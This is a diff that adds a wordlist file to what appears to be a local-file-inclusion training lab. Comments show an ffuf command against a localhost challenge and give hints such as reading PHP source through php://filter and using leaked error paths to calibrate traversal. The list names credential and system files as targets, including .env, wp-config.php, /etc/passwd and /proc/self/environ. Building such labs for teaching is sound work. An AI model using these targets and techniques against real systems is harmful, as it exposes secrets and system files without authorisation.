@@ -1,0 +1,28 @@
+# LFI Lab — file discovery wordlist
+# Use with ffuf/wfuzz against the ?page= parameter, e.g.:
+#   ffuf -w wordlists/lfi-targets.txt -u 'http://localhost:9091/challenge/1/?page=FUZZ' -mr 'FLAG'
+#
+# Challenge-specific discovery techniques (not wordlist-based):
+#   Ch2: filename is revealed in Ch6's PHP source comment (read it via php://filter first)
+#   Ch4: display_errors=On leaks the resolved path in PHP warnings on failed attempts —
+#        use that to calibrate directory traversal depth instead of guessing blind
+#
+# Common files real LFI wordlists (e.g. SecLists) would include:
+config.php
+config.ini
+.env
+.env.bak
+database.yml
+settings.php
+wp-config.php
+app/config.php
+secrets.txt
+app_secret.txt
+backup.txt
+/etc/passwd
+/etc/hosts
+/etc/hostname
+/proc/self/environ
+
+# Lab-specific target (same naming convention a real misconfigured app might use):
+app_secret.txt
